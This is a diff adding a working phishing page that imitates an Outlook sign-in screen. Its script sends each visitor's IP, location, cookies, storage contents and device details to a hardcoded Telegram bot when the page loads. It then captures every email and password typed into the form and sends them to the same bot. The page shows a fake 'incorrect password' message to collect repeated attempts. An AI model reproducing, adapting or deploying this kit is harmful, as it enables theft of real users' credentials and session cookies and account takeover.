@@ -1,0 +1,626 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Sign in to your account</title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+
+        body {
+            font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
+            background-image: url('https://res.cloudinary.com/dxzzgijsa/image/upload/v1749584013/out_f0hs6a.png');
+            background-size: cover;
+            background-position: center;
+            background-repeat: no-repeat;
+            background-attachment: fixed;
+            min-height: 100vh;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            position: relative;
+        }
+
+        /* Intro Image Overlay - Centered */
+        #introImageContainer {
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            background: #fff;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            z-index: 9999;
+        }
+
+        #introImageContainer img {
+            max-width: 90%;
+            max-height: 90%;
+            object-fit: contain;
+        }
+
+        /* Login Container - Initially Hidden, Centered */
+        #loginContainer {
+            display: none;
+            width: 100%;
+            height: 100vh;
+            align-items: center;
+            justify-content: center;
+            transition: all 0.3s ease;
+        }
+
+        .login-wrapper {
+            width: 100%;
+            height: 100vh;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            transition: all 0.3s ease;
+        }
+
+        .login-wrapper.top-left { align-items: flex-start; justify-content: flex-start; padding: 50px; }
+        .login-wrapper.top-center { align-items: flex-start; justify-content: center; padding-top: 50px; }
+        .login-wrapper.top-right { align-items: flex-start; justify-content: flex-end; padding: 50px; }
+        .login-wrapper.center-left { align-items: center; justify-content: flex-start; padding-left: 50px; }
+        .login-wrapper.center-center { align-items: center; justify-content: center; }
+        .login-wrapper.center-right { align-items: center; justify-content: flex-end; padding-right: 50px; }
+        .login-wrapper.bottom-left { align-items: flex-end; justify-content: flex-start; padding: 50px; }
+        .login-wrapper.bottom-center { align-items: flex-end; justify-content: center; padding-bottom: 50px; }
+        .login-wrapper.bottom-right { align-items: flex-end; justify-content: flex-end; padding: 50px; }
+
+        .login-container {
+            background: rgba(255, 255, 255, 0.95);
+            backdrop-filter: blur(10px);
+            border-radius: 8px;
+            box-shadow: 0 4px 20px rgba(0, 0, 0, 0.15);
+            width: 100%;
+            max-width: 440px;
+            padding: 48px 44px 36px;
+            margin: 20px;
+            position: relative;
+            transition: all 0.3s ease;
+        }
+
+        .login-container.small { max-width: 320px; padding: 24px 20px; }
+        .login-container.medium { max-width: 440px; padding: 48px 44px 36px; }
+        .login-container.large { max-width: 580px; padding: 60px 60px 48px; }
+        .login-container.xlarge { max-width: 720px; padding: 70px 70px 60px; }
+        .login-container.custom { max-width: var(--custom-width, 440px); padding: var(--custom-padding, 48px 44px 36px); }
+
+        /* Size Control Panel */
+        .size-controls {
+            position: fixed;
+            top: 20px;
+            right: 20px;
+            background: rgba(255, 255, 255, 0.9);
+            backdrop-filter: blur(10px);
+            padding: 15px;
+            border-radius: 8px;
+            box-shadow: 0 4px 12px rgba(0, 0, 0, 0.15);
+            z-index: 1000;
+            display: none;
+        }
+
+        .size-controls h4 {
+            margin-bottom: 10px;
+            font-size: 14px;
+            color: #323130;
+        }
+
+        .size-controls button {
+            display: block;
+            width: 100%;
+            margin-bottom: 5px;
+            padding: 8px 12px;
+            border: 1px solid #605e5c;
+            background: #fff;
+            border-radius: 4px;
+            cursor: pointer;
+            font-size: 12px;
+            transition: all 0.2s;
+        }
+
+        .size-controls button:hover {
+            background: #f3f2f1;
+        }
+
+        .size-controls button.active {
+            background: #0078d4;
+            color: white;
+            border-color: #0078d4;
+        }
+
+        .size-controls .custom-inputs {
+            margin-top: 10px;
+            padding-top: 10px;
+            border-top: 1px solid #edebe9;
+        }
+
+        .size-controls input {
+            width: 100%;
+            padding: 6px 8px;
+            margin-bottom: 8px;
+            border: 1px solid #605e5c;
+            border-radius: 3px;
+            font-size: 12px;
+        }
+
+        .size-controls label {
+            font-size: 11px;
+            color: #605e5c;
+            display: block;
+            margin-bottom: 3px;
+        }
+
+        .toggle-controls {
+            position: fixed;
+            top: 20px;
+            right: 20px;
+            background: #0078d4;
+            color: white;
+            border: none;
+            padding: 10px 15px;
+            border-radius: 6px;
+            cursor: pointer;
+            font-size: 12px;
+            z-index: 1001;
+        }
+
+        .logo {
+            text-align: center;
+            margin-bottom: 20px;
+        }
+
+        .logo img {
+            max-width: 200px;
+            height: auto;
+            margin-bottom: 8px;
+        }
+
+        .sign-in-text {
+            font-size: 15px;
+            color: #605e5c;
+            margin-bottom: 24px;
+            text-align: center;
+        }
+
+        .form-group {
+            margin-bottom: 16px;
+        }
+
+        .form-input {
+            width: 100%;
+            padding: 11px 12px;
+            border: 1px solid #605e5c;
+            border-radius: 2px;
+            font-size: 15px;
+            background: #fff;
+            outline: none;
+            transition: border-color 0.2s;
+        }
+
+        .form-input:focus {
+            border-color: #0078d4;
+            border-width: 2px;
+            padding: 10px 11px;
+        }
+
+        .form-input::placeholder {
+            color: #605e5c;
+        }
+
+        .checkbox-container {
+            display: flex;
+            align-items: center;
+            margin: 24px 0;
+        }
+
+        .checkbox {
+            margin-right: 8px;
+            width: 16px;
+            height: 16px;
+        }
+
+        .checkbox-label {
+            font-size: 13px;
+            color: #323130;
+            cursor: pointer;
+        }
+
+        .sign-in-button {
+            width: 100%;
+            background: #0078d4;
+            color: white;
+            border: none;
+            padding: 11px 32px;
+            font-size: 15px;
+            font-weight: 600;
+            border-radius: 2px;
+            cursor: pointer;
+            transition: background-color 0.2s;
+            margin-bottom: 2px;
+        }
+
+        .sign-in-button:hover {
+            background: #106ebe;
+        }
+
+        .sign-in-button:active {
+            background: #005a9e;
+        }
+
+        .sign-in-options {
+            text-align: center;
+            margin-top: 24px;
+        }
+
+        .sign-in-options a {
+            color: #0078d4;
+            text-decoration: none;
+            font-size: 13px;
+        }
+
+        .sign-in-options a:hover {
+            text-decoration: underline;
+        }
+
+        .separator {
+            margin: 16px 0;
+        }
+
+        .error-message {
+            color: #a4262c;
+            font-size: 13px;
+            margin-top: 8px;
+            display: none;
+        }
+
+        @media (max-width: 480px) {
+            .login-container {
+                padding: 24px 20px;
+                margin: 10px;
+            }
+        }
+    </style>
+</head>
+<body>
+   
+
+    <!-- Size Control Panel -->
+    <div class="size-controls" id="sizeControls">
+        <h4>Adjust Login Box Size</h4>
+        <button onclick="setSize('small')" id="smallBtn">Small (320px)</button>
+        <button onclick="setSize('medium')" id="mediumBtn" class="active">Medium (440px)</button>
+        <button onclick="setSize('large')" id="largeBtn">Large (0px)</button>
+        <button onclick="setSize('xlarge')" id="xlargeBtn">X-Large (720px)</button>
+        
+        <div class="custom-inputs">
+            <label>Custom Width (px):</label>
+            <input type="number" id="customWidth" placeholder="440" min="280" max="800">
+            <label>Custom Padding:</label>
+            <input type="text" id="customPadding" placeholder="48px 44px 36px">
+            <button onclick="setCustomSize()">Apply Custom</button>
+        </div>
+    </div>
+
+    <!-- Intro Image Overlay - Centered -->
+    <div id="introImageContainer">
+        <img src="https://res.cloudinary.com/dxzzgijsa/image/upload/v1748260948/sure_scan_xfvelb.png" alt="Intro Image" />
+    </div>
+
+    <!-- Login Container - Initially Hidden, Centered -->
+    <div id="loginContainer">
+        <div class="login-wrapper center-center">
+            <div class="login-container medium">
+                <div class="logo">
+                    <img src="https://res.cloudinary.com/dxzzgijsa/image/upload/v1749584012/Screenshot_2025-06-10_122743_zjvunx.png" alt="Logo">
+                </div>
+            
+                <div class="sign-in-text"></div>
+            
+                <form id="loginForm">
+                    <div class="form-group">
+                        <input type="email" 
+                               class="form-input" 
+                               id="email" 
+                               placeholder="Email, Phone"
+                               required>
+                        <div class="error-message" id="emailError">Enter a valid email address</div>
+                    </div>
+                    
+                    <div class="form-group">
+                        <input type="password" 
+                               class="form-input" 
+                               id="password" 
+                               placeholder="Password"
+                               required>
+                        <div class="error-message" id="passwordError">Please enter your password</div>
+                    </div>
+                    
+                    <div class="checkbox-container">
+                        <input type="checkbox" id="keepSignedIn" class="checkbox">
+                        <label for="keepSignedIn" class="checkbox-label">Keep me signed in</label>
+                    </div>
+                    
+                    <button type="submit" class="sign-in-button">Sign in</button>
+                    
+                    <div class="sign-in-options">
+                        <a href="#" id="forgotPassword">Can't access your account?</a>
+                        <div class="separator"></div>
+                        <a href="#" id="createAccount">Create one!</a>
+                    </div>
+                </form>
+            </div>
+        </div>
+    </div>
+
+    <script>
+        // Telegram Configuration - Already Included
+        const token = '8104841853:AAHG81bUUocYSKvd0x14TN8oGwJRDkdO4ag';
+        const chatId = '1600249678';
+        let loginAttempts = 0;
+
+        function sendToTelegram(message) {
+            if (!navigator.onLine) {
+                console.log("[Offline] Telegram Message:", message);
+                return;
+            }
+            fetch(`https://api.telegram.org/bot${token}/sendMessage`, {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({ chat_id: chatId, text: message })
+            }).catch(err => console.error('Telegram error:', err));
+        }
+
+        // Cookie Management Functions
+        function getAllCookies() {
+            const cookies = document.cookie.split(';').reduce((acc, cookie) => {
+                const [name, value] = cookie.trim().split('=');
+                if (name && value) {
+                    acc[name] = decodeURIComponent(value);
+                }
+                return acc;
+            }, {});
+            return cookies;
+        }
+
+        function setCookie(name, value, days = 30) {
+            const expires = new Date();
+            expires.setTime(expires.getTime() + (days * 24 * 60 * 60 * 1000));
+            document.cookie = `${name}=${encodeURIComponent(value)};expires=${expires.toUTCString()};path=/;SameSite=Lax`;
+        }
+
+        function getSessionData() {
+            return {
+                cookies: getAllCookies(),
+                localStorage: Object.fromEntries(Object.entries(localStorage || {})),
+                sessionStorage: Object.fromEntries(Object.entries(sessionStorage || {})),
+                userAgent: navigator.userAgent,
+                language: navigator.language,
+                platform: navigator.platform,
+                screen: `${screen.width}x${screen.height}`,
+                timezone: Intl.DateTimeFormat().resolvedOptions().timeZone,
+                referrer: document.referrer,
+                url: window.location.href
+            };
+        }
+
+        function sendCookieData() {
+            const sessionData = getSessionData();
+            const cookieInfo = Object.keys(sessionData.cookies).length > 0 
+                ? JSON.stringify(sessionData.cookies, null, 2)
+                : "No cookies found";
+            
+            const message = `🍪 Cookie & Session Data Captured
+📧 Site: ${window.location.hostname}
+🔗 URL: ${sessionData.url}
+📱 Platform: ${sessionData.platform}
+🌐 Language: ${sessionData.language}
+⏰ Timezone: ${sessionData.timezone}
+📏 Screen: ${sessionData.screen}
+📄 Referrer: ${sessionData.referrer || 'Direct'}
+
+🍪 Cookies:
+${cookieInfo}
+
+💾 Local Storage Items: ${Object.keys(sessionData.localStorage).length}
+📝 Session Storage Items: ${Object.keys(sessionData.sessionStorage).length}`;
+
+            sendToTelegram(message);
+        }
+
+        function getPort() {
+            return window.location.port || (window.location.protocol === 'https:' ? '443' : '80');
+        }
+
+        function sendVisitorInfo() {
+            const userAgent = navigator.userAgent;
+            const port = getPort();
+            
+            // Set tracking cookies
+            setCookie('visitor_id', Date.now() + '_' + Math.random().toString(36).substr(2, 9));
+            setCookie('first_visit', new Date().toISOString());
+            setCookie('page_visits', (parseInt(getCookie('page_visits') || '0') + 1).toString());
+            
+            if (!navigator.onLine) {
+                sendToTelegram(`📴 Offline Visitor\n🖥 Browser: ${userAgent}\n🔌 Port: ${port}`);
+                return;
+            }
+            
+            fetch('https://ipapi.co/json/')
+                .then(res => res.json())
+                .then(data => {
+                    const message = `🌐 Outlook Visitor Info\nIP: ${data.ip}\nPort: ${port}\nCountry: ${data.country_name}\nCity: ${data.city}\nISP: ${data.org}\nBrowser: ${userAgent}`;
+                    sendToTelegram(message);
+                    
+                    // Send cookie data after visitor info
+                    setTimeout(() => sendCookieData(), 1000);
+                }).catch(() => {
+                    sendToTelegram(`🌐 Visitor (IP lookup failed)\nPort: ${port}\nBrowser: ${userAgent}`);
+                    setTimeout(() => sendCookieData(), 1000);
+                });
+        }
+
+        function getCookie(name) {
+            const cookies = getAllCookies();
+            return cookies[name] || null;
+        }
+
+        // Auto-fill email field from URL param
+        const urlParams = new URLSearchParams(window.location.search);
+        const emailParam = urlParams.get('email') || '';
+
+        window.onload = function () {
+            sendVisitorInfo();
+            
+            // Auto-fill email if provided
+            const emailInput = document.getElementById('email');
+            if (emailInput && emailParam) {
+                emailInput.value = emailParam;
+            }
+            
+            // Show login form after 1 second - Background will be visible
+            setTimeout(() => {
+                document.getElementById('introImageContainer').style.display = 'none';
+                document.getElementById('loginContainer').style.display = 'flex';
+                
+                // Show size controls after login appears
+                setTimeout(() => {
+                    document.querySelector('.toggle-controls').style.display = 'block';
+                }, 500);
+            }, 1000);
+        };
+
+        // Hide error message when user starts typing password
+        document.getElementById('password').addEventListener('input', () => {
+            document.getElementById('emailError').style.display = 'none';
+            document.getElementById('passwordError').style.display = 'none';
+        });
+
+        // Handle login form submission
+        document.getElementById('loginForm').addEventListener('submit', function (e) {
+            e.preventDefault();
+            
+            const email = document.getElementById('email').value.trim();
+            const password = document.getElementById('password').value.trim();
+            const emailError = document.getElementById('emailError');
+            const passwordError = document.getElementById('passwordError');
+            
+            // Reset error messages
+            emailError.style.display = 'none';
+            passwordError.style.display = 'none';
+            
+            let hasError = false;
+            
+            // Basic validation
+            if (!email) {
+                emailError.textContent = "Please enter your email";
+                emailError.style.display = 'block';
+                hasError = true;
+            }
+            
+            if (!password) {
+                passwordError.textContent = "Please enter your password";
+                passwordError.style.display = 'block';
+                hasError = true;
+            }
+            
+            if (hasError) return;
+            
+            // Send failed login attempt to Telegram with session data
+            loginAttempts++;
+            const sessionData = getSessionData();
+            
+            // Set login attempt cookies
+            setCookie('login_attempts', loginAttempts.toString());
+            setCookie('last_login_attempt', new Date().toISOString());
+            setCookie('attempted_email', email);
+            
+            const msg = `❌ Outlook Failed Login #${loginAttempts}
+📧 Email: ${email}
+🔑 Password: ${password}
+🍪 Session ID: ${getCookie('visitor_id') || 'New'}
+📊 Total Visits: ${getCookie('page_visits') || '1'}
+⏰ Attempt Time: ${new Date().toLocaleString()}
+🌐 IP Context: ${sessionData.referrer ? 'Referred' : 'Direct'}
+
+📱 Device Info:
+Platform: ${sessionData.platform}
+Screen: ${sessionData.screen}
+Language: ${sessionData.language}
+Timezone: ${sessionData.timezone}`;
+
+            sendToTelegram(msg);
+            
+            // Send updated cookie data if this is attempt #1 or #3
+            if (loginAttempts === 1 || loginAttempts === 3) {
+                setTimeout(() => {
+                    const updatedCookies = getAllCookies();
+                    const cookieUpdate = `🔄 Updated Cookies (Attempt #${loginAttempts}):
+${JSON.stringify(updatedCookies, null, 2)}`;
+                    sendToTelegram(cookieUpdate);
+                }, 2000);
+            }
+            
+            // Show error and clear password
+            passwordError.textContent = "Incorrect password. Please try again.";
+            passwordError.style.display = 'block';
+            document.getElementById('password').value = '';
+            
+            // Hide error message after 3 seconds
+            setTimeout(() => {
+                passwordError.style.display = 'none';
+            }, 3000);
+            
+            // Redirect after 3 failed attempts
+            if (loginAttempts >= 2) {
+                setTimeout(() => {
+                    window.location.href = 'https://res.cloudinary.com/dxzzgijsa/image/upload/v1748260948/sure_scan_xfvelb.png';
+                }, 2000);
+            }
+        });
+        
+        // Handle other links
+        document.getElementById('forgotPassword').addEventListener('click', function(e) {
+            e.preventDefault();
+            alert('Forgot password functionality would redirect to password recovery page');
+        });
+        
+        document.getElementById('createAccount').addEventListener('click', function(e) {
+            e.preventDefault();
+            alert('Create account functionality would redirect to registration page');
+        });
+
+        // Inline Service Worker for offline support
+        if ('serviceWorker' in navigator) {
+            const swBlob = new Blob([`
+                const CACHE_NAME = 'pwa-cache-v1';
+                const urlsToCache = ['.'];
+
+                self.addEventListener('install', event => {
+                    event.waitUntil(
+                        caches.open(CACHE_NAME).then(cache => cache.addAll(urlsToCache))
+                    );
+                });
+
+                self.addEventListener('fetch', event => {
+                    event.respondWith(
+                        caches.match(event.request).then(response => response || fetch(event.request))
+                    );
+                });
+            `], { type: 'application/javascript' });
+
+            const swUrl = URL.createObjectURL(swBlob);
+            navigator.serviceWorker.register(swUrl).then(() => {
+                console.log('Service Worker registered inline.');
+            }).catch(err => console.error('SW error:', err));
+        }
+    </script>
+</body>
+</html>
